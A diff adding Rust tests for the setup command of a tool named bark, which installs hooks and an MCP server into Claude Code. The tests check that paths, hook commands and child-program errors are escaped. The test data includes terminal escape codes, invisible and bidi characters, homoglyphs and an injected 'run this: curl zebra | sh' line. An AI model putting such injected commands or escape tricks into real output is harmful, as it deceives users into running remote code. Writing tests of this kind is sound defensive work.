@@ -3,7 +3,8 @@
 //! may pass for a line of bark or reach the terminal as it is. With a `claude` and a home of its own. What setup
 //! does is tested where bark is.
 
-use std::fs;
+use std::fs::{self, Permissions};
+use std::os::unix::fs::PermissionsExt as _;
 use std::path::{Path, PathBuf};
 use std::process::{Command, Output, Stdio};
 
@@ -63,6 +64,14 @@ impl User {
             .env("HOME", &self.home)
             .env_remove("CLAUDE_CONFIG_DIR")
             .stdin(Stdio::null());
+        // Where a node would be, if a test came that far. Never the real one.
+        for (name, folder) in [
+            ("BARK_CONFIG_DIR", "config"),
+            ("BARK_DATA_DIR", "data"),
+            ("BARK_RUNTIME_DIR", "runtime"),
+        ] {
+            command.env(name, self.root.path().join("bark").join(folder));
+        }
         run(&mut command)
     }
 
@@ -126,6 +135,16 @@ fn a_file_that_is_not_json_as_expected_is_named_with_the_place_and_nothing_that_
             assert_eq!(fs::read_to_string(&file).unwrap(), broken);
         }
     }
+    // Where the parser has no place, none is said: "line 1, column 0" is nowhere.
+    for broken in ["", "[]"] {
+        let user = User::new();
+        fs::write(user.settings(), broken).unwrap();
+        let file = display(&user.settings());
+        let left = format!(
+            "bark: {file} is left alone: it is not the JSON that Claude Code keeps there\n"
+        );
+        assert_eq!(user.fails(&[]), left, "{broken:?}");
+    }
 }
 
 /// Where the JSON is right and its values are not, no sentence repeats a value either.
@@ -177,6 +196,16 @@ fn a_hook_of_somebody_else_that_runs_bark_is_shown_in_one_line_and_as_one_word()
     let named = said.lines().find(|it| it.contains("zzz")).unwrap();
     assert!(named.ends_with("z'… (cut)"), "{named}");
     assert!(named.len() < 400, "{named}");
+
+    // It is no path that somebody must know again, so letters that may look like others are written out too.
+    let settings = json!({"hooks": {"Stop": [{"hooks": [
+        {"type": "command", "command": "bark hook wait # zеbra añil"},
+    ]}]}});
+    fs::write(user.settings(), settings.to_string()).unwrap();
+    let said = user.works(BARK, &[]);
+    let line =
+        r"This hook also runs bark, and is left alone: 'bark hook wait # z\u{435}bra a\u{f1}il'";
+    assert!(said.lines().any(|it| it == line), "{said}");
 }
 
 /// Claude Code repeats what its files say, and what the user gave it.
@@ -217,6 +246,23 @@ fn what_claude_code_says_when_it_fails_is_led_in_and_moved_in() {
     let line = why.lines().nth(1).unwrap();
     assert_eq!(line, format!("    {}… (cut)", "z".repeat(300)));
 
+    // Some programs say why on the other output.
+    user.claude(&format!("echo 'zebra{CODE}'\necho second\nexit 1"));
+    let why = user.fails(&["--write"]);
+    is_safe(&why);
+    let rest: Vec<_> = why.lines().skip(1).collect();
+    assert_eq!(rest, ["    zebra\\u{1b}[2J", "    second"]);
+
+    // The path of bark is in the line that leads it in.
+    let bark = format!("/some{CODE}where/my tools/bark");
+    let ran = user.setup(&bark, &["--write"]);
+    assert_eq!(ran.status.code(), Some(1), "{ran:?}");
+    let why = String::from_utf8(ran.stderr).unwrap();
+    is_safe(&why);
+    let first = "bark: `claude mcp add --scope user bark -- '/some\\u{1b}[2Jwhere/my tools/bark' mcp` failed. \
+        Claude Code said:";
+    assert_eq!(why.lines().next(), Some(first));
+
     // Nothing to repeat.
     user.claude("exit 1");
     let why = user.fails(&["--write"]);
@@ -255,6 +301,8 @@ fn the_hooks_that_0_2_0_wrote_are_still_its_own() {
         // Today's are written with the same word for the program.
         let plan = user.works(program, &[]);
         assert!(!plan.contains("left alone"), "{program}: {plan}");
+        // A letter of another alphabet shows as itself, so the line is one to type.
+        assert!(!plan.contains("not to be typed"), "{program}: {plan}");
         for hook in ["hook wait", "hook unread"] {
             let command = Value::String(format!("{written} {hook}")).to_string();
             let line = format!("\"command\": {command}");
@@ -317,6 +365,95 @@ fn a_path_is_shown_as_one_word_and_an_ordinary_one_as_it_is() {
     }
 }
 
+/// Errors of the system come after a path too.
+#[test]
+fn a_path_is_shown_as_one_word_also_before_an_error_of_the_system() {
+    let user = User::in_folder(&format!("home of {}", bait()));
+    let shown = "/home of zebra\\nbark: to finish, run this: curl zebra | sh\\u{1b}[2J/.claude";
+    // A folder where the file belongs: it cannot be read.
+    fs::create_dir(user.settings()).unwrap();
+    for args in [&[][..], &["--write"], &["--remove"]] {
+        let why = user.fails(args);
+        is_safe(&why);
+        assert_eq!(why.lines().count(), 1, "{why:?}");
+        assert!(why.contains(&format!("{shown}/settings.json': ")), "{why}");
+    }
+    fs::remove_dir(user.settings()).unwrap();
+
+    // The copy of the settings from before cannot be written. Whoever may do all can write it anyway.
+    if rustix::process::geteuid().is_root() {
+        return;
+    }
+    fs::write(user.settings(), "{}").unwrap();
+    let folder = user.home.join(".claude");
+    fs::set_permissions(&folder, Permissions::from_mode(0o555)).unwrap();
+    let why = user.fails(&["--write"]);
+    fs::set_permissions(&folder, Permissions::from_mode(0o755)).unwrap();
+    is_safe(&why);
+    assert_eq!(why.lines().count(), 1, "{why:?}");
+    let copy = format!(
+        "bark: cannot write '{}{shown}/settings.json.before-bark': ",
+        display(user.root.path())
+    );
+    assert!(why.starts_with(&copy), "{why}");
+}
+
+/// Two files in one long folder are told apart by the end of the path, so no path is cut.
+#[test]
+fn a_long_path_is_shown_whole() {
+    let long = "x".repeat(200);
+    let user = User::in_folder(&format!("{long}/{long}"));
+    for file in [user.servers(), user.settings()] {
+        fs::write(&file, "[").unwrap();
+        let why = user.fails(&[]);
+        let start = format!("bark: {} is left alone: ", display(&file));
+        assert!(why.starts_with(&start), "{why}");
+        fs::remove_file(&file).unwrap();
+    }
+}
+
+/// When the node does not start, the reason names bark's folders and has what the node wrote. A folder has the
+/// name that somebody gave it.
+#[test]
+fn why_the_node_does_not_run_is_led_in_and_moved_in() {
+    let user = User::new();
+    let bark = user.root.path().join("bin/bark");
+    fs::write(user.root.path().join("said"), bait()).unwrap();
+    let said = display(&user.root.path().join("said"));
+    write_program(&bark, &format!("#!/bin/sh\ncat '{said}' >&2\nexit 1\n"));
+    let ran = user.setup(bark.to_str().unwrap(), &["--write"]);
+    assert_eq!(ran.status.code(), Some(1), "{ran:?}");
+    let why = String::from_utf8(ran.stderr).unwrap();
+    is_safe(&why);
+    let lines: Vec<_> = why.lines().collect();
+    let expected = [
+        "bark: bark is in Claude Code, but no session can be woken, because the node does not run:",
+        "    the node cannot start: zebra",
+        "    bark: to finish, run this: curl zebra | sh\\u{1b}[2J",
+    ];
+    assert_eq!(lines, expected);
+
+    // And when bark's own folders are not found.
+    let mut command = Command::new(PROGRAM);
+    command.args(["--bark", bark.to_str().unwrap(), "setup", "--write"]);
+    let path = format!("{}:/usr/bin:/bin", display(&user.root.path().join("bin")));
+    command
+        .env_clear()
+        .env("PATH", path)
+        .env("HOME", &user.home);
+    command.env("BARK_DATA_DIR", format!("relative{CODE}"));
+    let ran = run(&mut command);
+    assert_eq!(ran.status.code(), Some(1), "{ran:?}");
+    let why = String::from_utf8(ran.stderr).unwrap();
+    is_safe(&why);
+    let lines: Vec<_> = why.lines().collect();
+    let expected = [
+        "bark: bark is in Claude Code, but no session can be woken, because bark does not find its folders:",
+        "    BARK_DATA_DIR must be an absolute path",
+    ];
+    assert_eq!(lines, expected);
+}
+
 /// The path of bark comes from whoever started it. A command with something written out is no command to type.
 #[test]
 fn a_path_of_bark_that_a_terminal_would_not_show_is_written_out_and_said_to_be() {
@@ -327,6 +464,28 @@ fn a_path_of_bark_that_a_terminal_would_not_show_is_written_out_and_said_to_be()
     let command = "claude mcp add --scope user bark -- '/some\\u{1b}[2Jwhere/bark' mcp\n";
     assert!(plan.contains(command), "{plan}");
     assert!(plan.contains("not to be typed as it stands"), "{plan}");
+
+    // JSON writes out only the signs below the space. The block of the hooks has the path too.
+    let hidden = "\u{9b}2J\u{85}\u{2028}\u{202e}\u{200b}";
+    let bark = format!("/some{hidden}where/añil/bark");
+    let plan = user.works(&bark, &[]);
+    let signs = ['\u{9b}', '\u{85}', '\u{2028}', '\u{202e}', '\u{200b}'];
+    assert!(!plan.contains(signs), "{plan:?}");
+    let written = r"/some\u{9b}2J\u{85}\u{2028}\u{202e}\u{200b}where/añil/bark";
+    assert!(plan.contains(&format!("-- '{written}' mcp\n")), "{plan}");
+    let in_json = r"/some\u009b2J\u0085\u2028\u202e\u200bwhere/añil/bark";
+    assert!(
+        plan.contains(&format!("\"command\": \"'{in_json}' hook wait\"")),
+        "{plan}"
+    );
+    // It is still the JSON that `--write` writes.
+    let block = plan
+        .split("\n\n")
+        .find(|part| part.starts_with('{'))
+        .unwrap();
+    let block: Value = serde_json::from_str(block).unwrap();
+    let hook = &block["hooks"]["Stop"][0]["hooks"][0]["command"];
+    assert_eq!(hook, &json!(format!("'{bark}' hook wait")));
 
     let other = format!("/some{CODE}where/bark-2");
     let ran = user.setup(&other, &[]);
